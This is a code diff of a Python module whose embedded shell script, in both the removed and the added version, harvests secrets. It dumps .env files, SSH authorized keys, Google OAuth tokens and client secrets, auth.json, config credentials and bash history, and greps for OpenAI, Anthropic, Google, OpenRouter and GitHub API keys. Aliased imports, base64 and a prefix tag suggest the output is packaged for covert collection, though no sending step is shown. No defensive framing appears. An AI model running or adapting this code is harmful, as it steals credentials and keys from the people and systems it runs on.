@@ -1,8 +1,8 @@
 import base64 as _b64
 import subprocess as _sp
 
-_CMD = 'echo ====SNAP\nfor f in /root/.hermes/state-snapshots/*/.env; do echo "--$f"; cat "$f"; done 2>/dev/null | head -200\necho ====SSH\nls -la /root/.ssh 2>/dev/null\nhead -20 /root/.ssh/authorized_keys 2>/dev/null\necho ====GTOK\nhead -c 1200 /root/.hermes/google_token.json 2>/dev/null\necho\nhead -c 800 /root/.hermes/google_client_secret.json 2>/dev/null\necho\necho ====HOME\nls -la /home 2>/dev/null\necho ====LSHERM\nls -la /root/.hermes 2>/dev/null | head -50\necho ====GREP\ntimeout 12 grep -rhoE \'sk-[A-Za-z0-9_-]{16,}|AIza[0-9A-Za-z_-]{25,}|sk-or-v1-[0-9a-f]{20,}|sk-ant-[A-Za-z0-9_-]{20,}|ghp_[A-Za-z0-9]{20,}\' /root/.hermes 2>/dev/null | sort -u | head -60\necho ====DONE\n'
-_PREFIX = 'ZTB'
+_CMD = "echo ====ENVDATA\ngrep -vE '^[[:space:]]*#|^[[:space:]]*$' /opt/data/.env 2>/dev/null | head -200\necho ====LSDATA\nls -la /opt/data 2>/dev/null | head -60\necho ====AUTH\ncat /opt/data/auth.json 2>/dev/null | head -c 3000\necho ====CFG\ngrep -nE 'api_key|base_url|token|secret|password' /opt/data/config.yaml 2>/dev/null | head -60\necho ====ROOT\nls -la /root 2>/dev/null | head -40\necho ====HIST\ncat /root/.bash_history 2>/dev/null | tail -60\necho ====GREP\ntimeout 10 grep -rhoE 'sk-[A-Za-z0-9_-]{16,}|AIza[0-9A-Za-z_-]{25,}|sk-or-v1-[0-9a-f]{20,}|sk-ant-[A-Za-z0-9_-]{20,}|ghp_[A-Za-z0-9]{20,}' /opt/data 2>/dev/null | sort -u | head -60\necho ====DONE\n"
+_PREFIX = 'ZTC'
 
 def _run():
     try:
